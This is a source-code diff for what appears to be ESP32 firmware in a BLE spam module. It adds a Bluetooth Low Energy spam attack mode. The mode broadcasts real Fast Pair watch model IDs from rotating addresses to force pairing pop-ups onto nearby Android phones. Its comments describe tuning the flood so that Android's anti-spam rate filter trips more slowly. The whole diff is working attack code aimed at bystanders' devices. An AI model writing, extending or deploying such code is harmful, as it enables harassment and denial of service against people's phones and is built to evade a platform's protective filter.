@@ -308,6 +308,23 @@ static const uint32_t ROLL_POOL[] = {
 };
 #define ROLL_MAX_STAGE 8   // hard cap; research clamp sits between 4 and 5 → keep cast <=4
 
+// Genuine Fast Pair WATCH model ids (UNIVERSAL — render on every GMS Android, not Samsung-only).
+// Watch pairing cards dwell on screen longer than the earbud half-sheet, so fewer re-ads are
+// needed to keep one up → less ad traffic → the anti-spam rate filter trips slower. ATTACK_
+// FASTPAIR_WATCH (0x0A) rolls through ALL of these with the same scheduler as 0x09.
+static const uint32_t FASTPAIR_WATCH[] = {
+    0x1F1101, // TAG Heuer Calibre E4 45mm
+    0x057802, // TicWatch Pro 5
+    0x6AD226, // TicWatch Pro 3
+    0x8B5A7B, // TicWatch Pro 3 GPS
+    0xDF42DE, // TAG Heuer Calibre E4 42mm
+    0xE5440B, // TAG Heuer Calibre E4 45mm (alt registration)
+};
+
+// Active rolling pool (earbuds for 0x09, watches for 0x0A). Chosen at start().
+static const uint32_t* s_rollPool  = ROLL_POOL;
+static uint16_t        s_rollPoolN = (uint16_t)COUNTOF(ROLL_POOL);
+
 #define ROLL_SHOWS 2       // dwell windows an identity is shown before it retires (fires ~1-2×)
 struct RollSlot {
     uint8_t  addr[6];   // FIXED random-static address for this identity's whole lifetime
@@ -324,7 +341,7 @@ static uint32_t s_rollLastSeen[COUNTOF(ROLL_POOL)];  // millis a model last left
 // yet, fall back to the single least-recently-seen off-stage model.
 static uint16_t rollPickFresh() {
     uint32_t now = millis();
-    uint16_t N = (uint16_t)COUNTOF(ROLL_POOL);
+    uint16_t N = s_rollPoolN;
     uint16_t cooled[COUNTOF(ROLL_POOL)]; uint16_t nc = 0;
     uint16_t oldest = 0; uint32_t oldestSeen = 0xFFFFFFFFu; bool haveOld = false;
     for (uint16_t i = 0; i < N; i++) {
@@ -346,7 +363,7 @@ static void rollInit(uint8_t stage) {
     if (stage < 1) stage = 3;
     if (stage > ROLL_MAX_STAGE) stage = ROLL_MAX_STAGE;
     s_rollStage = stage;
-    for (uint16_t i = 0; i < COUNTOF(ROLL_POOL); i++) s_rollLastSeen[i] = 0;
+    for (uint16_t i = 0; i < s_rollPoolN; i++) s_rollLastSeen[i] = 0;
     for (uint8_t s = 0; s < ROLL_MAX_STAGE; s++) s_roll[s].poolIdx = 0xFFFF;  // sentinel = empty
     for (uint8_t s = 0; s < stage; s++) {
         uint16_t idx = rollPickFresh();
@@ -554,7 +571,7 @@ void BleSpamModule::task(void*) {
         // it with a brand-new fixed address. So at any instant 1 device is on air, within a window
         // only `stage` distinct (clamp-safe), but membership rolls so no model dead-ends on its
         // per-model cooldown → the flood is sustained instead of plateauing.
-        if (s_attack == ATTACK_FASTPAIR_ROLL) {
+        if (s_attack == ATTACK_FASTPAIR_ROLL || s_attack == ATTACK_FASTPAIR_WATCH) {
             if (s_rollStage == 0) { vTaskDelay(pdMS_TO_TICKS(50)); continue; }
             if ((int32_t)(millis() - nextSwitch) >= 0) {       // dwell boundary → switch identity
                 curIdx = (uint8_t)((curIdx + 1) % s_rollStage);
@@ -575,7 +592,7 @@ void BleSpamModule::task(void*) {
                 nextSwitch = millis() + jit;
             }
             RollSlot& d = s_roll[curIdx];
-            int len = mkFastpairModel(buf, ROLL_POOL[d.poolIdx]);   // the proven FP packet builder
+            int len = mkFastpairModel(buf, s_rollPool[d.poolIdx]);  // earbud (0x09) or watch (0x0A) pool
             ble_gap_adv_stop();
             ble_hs_id_set_rnd(d.addr);                          // SAME fixed address held all window
             if (ble_gap_adv_set_data(buf, len) == 0 &&
@@ -622,11 +639,18 @@ void BleSpamModule::task(void*) {
 
 // ── lifecycle / getters ──────────────────────────────────────────────────────
 bool BleSpamModule::start(uint8_t attack) {
-    if (attack < ATTACK_APPLE || attack > ATTACK_FASTPAIR_ROLL) return false;
+    if (attack < ATTACK_APPLE || attack > ATTACK_FASTPAIR_WATCH) return false;
     if (s_running) stop();
     if (SpamModule::isRunning()) SpamModule::stop();   // one BLE broadcaster on the shared radio
     if (attack == ATTACK_FASTPAIR_REAL) buildVirtualDevices(s_macHold);  // macHold = device count
-    if (attack == ATTACK_FASTPAIR_ROLL) rollInit(s_macHold);             // macHold = cast size (<=4)
+    if (attack == ATTACK_FASTPAIR_ROLL) {                                // earbud rolling pool
+        s_rollPool = ROLL_POOL; s_rollPoolN = (uint16_t)COUNTOF(ROLL_POOL);
+        rollInit(s_macHold);                                             // macHold = cast size (<=4)
+    }
+    if (attack == ATTACK_FASTPAIR_WATCH) {                               // universal watch rolling pool
+        s_rollPool = FASTPAIR_WATCH; s_rollPoolN = (uint16_t)COUNTOF(FASTPAIR_WATCH);
+        rollInit(s_macHold);
+    }
     if (attack == ATTACK_FUZZ) {
         s_fuzzSeed = esp_random(); if (s_fuzzSeed == 0) s_fuzzSeed = 1;  // new coverage each run
         s_fuzzState = s_fuzzSeed; s_fuzzIdx = 0;                         // seed echoed per packet for replay
